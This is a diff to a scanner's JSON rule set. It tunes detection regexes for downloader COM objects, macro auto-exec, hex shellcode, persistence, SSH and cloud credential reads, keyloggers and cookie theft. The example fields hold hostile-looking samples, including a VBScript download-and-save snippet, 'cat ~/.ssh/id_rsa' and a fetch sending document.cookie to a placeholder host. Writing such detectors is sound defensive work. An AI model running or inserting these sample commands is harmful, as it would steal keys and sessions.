@@ -675,10 +675,10 @@
    "lang": [
     "any"
    ],
-   "re": "(?:MSXML2\\.(?:Server)?XMLHTTP|WinHttp\\.WinHttpRequest|Microsoft\\.XMLHTTP|URLDownloadToFile[AW]?|ADODB\\.Stream)",
+   "re": "(?:\\bURLDownloadToFile[AW]?\\b|WinHttp\\.WinHttpRequest[\\s\\S]{0,400}(?:ADODB\\.Stream|\\.SaveToFile|\\.Run\\b|Shell)|(?:MSXML2\\.(?:Server)?XMLHTTP|Microsoft\\.XMLHTTP)[\\s\\S]{0,800}(?:ADODB\\.Stream|\\.SaveToFile|\\.Run\\b|Shell\\b|\\.Exec\\b)|ADODB\\.Stream[\\s\\S]{0,400}\\.SaveToFile)",
    "flags": "i",
    "why": "COM objects used to download and save a payload from macros and scripts.",
-   "ex": "Set h = CreateObject(\"MSXML2.XMLHTTP\")"
+   "ex": "Set x = CreateObject(\"MSXML2.XMLHTTP\")\nx.Open \"GET\", u\nSet s = CreateObject(\"ADODB.Stream\")\ns.SaveToFile p"
   },
   {
    "id": "vba_autoexec",
@@ -687,7 +687,8 @@
    "sev": "medium",
    "attack": "T1059.005",
    "lang": [
-    "any"
+    "vba",
+    "vbscript"
    ],
    "re": "\\b(?:Auto_?Open|AutoExec|AutoClose|Document_Open|Workbook_Open|Document_Close|Workbook_BeforeClose)\\b",
    "flags": "i",
@@ -1057,7 +1058,9 @@
    "re": "(?:\\\\x[0-9a-f]{2}){12,}|(?:0x[0-9a-f]{2}\\s*,\\s*){16,}",
    "flags": "i",
    "why": "Bytes written as hex. Shellcode and hidden strings look like this.",
-   "ex": "\\x41\\x42\\x43\\x44\\x45\\x46\\x47\\x48\\x49\\x4a\\x4b\\x4c"
+   "ex": "buf = \"\\xfc\\x48\\x83\\xe4\\xf0\\xe8\\xc0\\x00\\x00\\x00\\x41\\x51\\x41\\x50\\x52\\x51\\x56\\x48\\x31\\xd2\"",
+   "not": "^(?:\\\\x[01][0-9a-f]){6}|^(?:0x[01][0-9a-f]\\s*,\\s*){6}",
+   "reject": "ascending"
   },
   {
    "id": "sh_base64_exec",
@@ -1189,7 +1192,7 @@
    "id": "per_systemd",
    "title": "systemd unit or enable",
    "cat": "persistence",
-   "sev": "medium",
+   "sev": "low",
    "attack": "T1543.002",
    "lang": [
     "any"
@@ -1558,7 +1561,7 @@
    "lang": [
     "any"
    ],
-   "re": "[\\\\/]\\.ssh[\\\\/](?:id_[a-z0-9_]+|authorized_keys|known_hosts)\\b|\\bid_(?:rsa|ed25519|ecdsa)\\b",
+   "re": "[\\\\/]\\.ssh[\\\\/]id_[a-z0-9_]+(?!\\.pub)\\b|\\bid_(?:rsa|ed25519|ecdsa)\\b(?!\\.pub)",
    "flags": "i",
    "why": "Reads private keys that unlock other servers.",
    "ex": "cat ~/.ssh/id_rsa"
@@ -1572,7 +1575,7 @@
    "lang": [
     "any"
    ],
-   "re": "\\.aws[\\\\/]credentials|\\.git-credentials|\\.docker[\\\\/]config\\.json|\\.kube[\\\\/]config|\\.npmrc\\b|(?:^|[\\s/\\\\\\\"'])\\.env\\b",
+   "re": "\\.aws[\\\\/]credentials|\\.git-credentials|\\.docker[\\\\/]config\\.json|\\.kube[\\\\/]config",
    "flags": "i",
    "why": "Cloud keys and tokens are stored here.",
    "ex": "cat ~/.aws/credentials"
@@ -1586,7 +1589,7 @@
    "lang": [
     "any"
    ],
-   "re": "\\b(?:GetAsyncKeyState|SetWindowsHookEx[AW]?|GetKeyboardState|pynput\\.keyboard)\\b|\\bkeylog(?:ger)?\\b",
+   "re": "\\b(?:GetAsyncKeyState|SetWindowsHookEx[AW]?|GetKeyboardState|pynput\\.keyboard)\\b|\\bkeylogger\\b",
    "flags": "i",
    "why": "Records what the user types.",
    "ex": "GetAsyncKeyState"
@@ -1642,7 +1645,7 @@
    "lang": [
     "any"
    ],
-   "re": "document\\.cookie[\\s\\S]{0,200}(?:fetch|XMLHttpRequest|sendBeacon|\\.src\\s*=)|(?:fetch|XMLHttpRequest|sendBeacon|\\.src\\s*=)[^\\n]{0,200}document\\.cookie",
+   "re": "document\\.cookie(?!\\s*=|\\.(?:indexOf|match|split|replace|length|test|search))[\\s\\S]{0,200}(?:fetch\\s*\\(|XMLHttpRequest|sendBeacon)|(?:fetch\\s*\\(|XMLHttpRequest|sendBeacon|\\.src\\s*=|location(?:\\.href)?\\s*=)[^\\n]{0,200}document\\.cookie(?!\\s*=|\\.(?:indexOf|match|split|replace|length|test|search))",
    "flags": "i",
    "why": "Steals session cookies.",
    "ex": "fetch('http://example.invalid/?c='+document.cookie)"
